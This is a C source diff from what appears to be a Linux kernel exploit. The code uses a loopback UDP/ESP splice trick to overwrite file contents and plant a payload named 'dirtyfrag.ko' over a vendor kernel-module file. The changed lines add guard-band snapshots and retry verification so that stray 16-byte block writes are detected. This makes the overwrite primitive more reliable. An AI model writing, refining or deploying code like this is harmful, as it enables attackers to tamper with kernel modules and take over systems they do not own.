@@ -431,16 +431,51 @@ static size_t patch_verify_pread(const char *path, const char *payload,
     return bad;
 }
 
+/* Snapshot a one-block guard band on each side of the patched region. A lost
+ * packet is not the only stray-write risk: a 16-byte block can land just
+ * outside the target range, and the target readback alone cannot see it. */
+static int guard_band_snapshot(const char *path, size_t foff, size_t len,
+                               uint8_t lo[16], uint8_t hi[16]) {
+    int fd = open(path, O_RDONLY);
+    if (fd < 0)
+        return -1;
+    int valid = 0;
+    if (foff >= 16 && pread(fd, lo, 16, (off_t)(foff - 16)) == 16)
+        valid |= 1;
+    if (pread(fd, hi, 16, (off_t)(foff + len)) == 16)
+        valid |= 2;
+    close(fd);
+    return valid;
+}
+
 /* o1s: write + verify + retry (loopback UDP can drop post-splice packets
  * before ESP decrypt; recompute IVs from current content each round). */
 static int g_round0_bad = 0; /* cumulative pre-arm first-round divergences, including vendor */
 static int patch_checked(const char *path, const char *payload, size_t len,
                          size_t foff, struct Reporter *reporter) {
+    uint8_t lo0[16] = {0}, hi0[16] = {0};
+    int guard_valid = guard_band_snapshot(path, foff, len, lo0, hi0);
+    if (guard_valid < 0) {
+        REPORTLN("verify %s: guard band snapshot failed", path);
+        return -1;
+    }
     for (int round = 0; round < 5; round++) {
         int rc = patch_file_cbc(path, payload, len, foff, 0, reporter);
         if (rc)
             return rc;
         size_t bad = patch_verify_pread(path, payload, len, foff, reporter);
+        if (bad != (size_t)-1) {
+            uint8_t lo1[16] = {0}, hi1[16] = {0};
+            int guard_now = guard_band_snapshot(path, foff, len, lo1, hi1);
+            if (guard_now < 0) {
+                REPORTLN("verify %s: guard band re-read failed", path);
+                bad++;
+            } else if (((guard_valid & 1) && (guard_now & 1) && memcmp(lo0, lo1, 16)) ||
+                       ((guard_valid & 2) && (guard_now & 2) && memcmp(hi0, hi1, 16))) {
+                REPORTLN("verify: GUARD BAND changed at %s+0x%zx", path, foff);
+                bad++;
+            }
+        }
         REPORTLN("verify %s: %zu/%zu bad (round %d)", path, bad, len / 16,
                  round);
         if (round == 0) {
@@ -513,6 +548,14 @@ static int patch_ko(struct Reporter *reporter) {
      * clean, recomputing IVs from current content each round. */
     int round;
     int verified = 0;
+    /* Guard band just past the payload: the target readback cannot see a block
+     * that landed outside the region. */
+    uint8_t vendor_guard[16] = {0};
+    int vendor_guard_valid = 0;
+    if (ko_len_padded + 16 <= (size_t)kHzH4KoTargetBytes &&
+        read_vendor_content((off_t)ko_len_padded, vendor_guard, reporter) == 0) {
+        vendor_guard_valid = 1;
+    }
     for (round = 0; round < 5; round++) {
     REPORTLN("* patch #2 round %d (%s <- dirtyfrag.ko, %zu bytes)", round, libbase_hzh4_ko_target, ko_len_padded);
     ret = patch_file_cbc(libbase_hzh4_ko_target, ko_buf, ko_len_padded, 0, 1, reporter);
@@ -530,6 +573,14 @@ static int patch_ko(struct Reporter *reporter) {
             if (memcmp(rb, ko_buf + i, 16) != 0) {
                 if (bad < 4)
                     REPORTLN("verify: MISMATCH at 0x%zx", i);
+                bad++;
+            }
+        }
+        if (vendor_guard_valid) {
+            uint8_t guard_now[16];
+            if (read_vendor_content((off_t)ko_len_padded, guard_now, reporter) == 0 &&
+                memcmp(guard_now, vendor_guard, 16) != 0) {
+                REPORTLN("verify: vendor GUARD BAND changed at 0x%zx", ko_len_padded);
                 bad++;
             }
         }
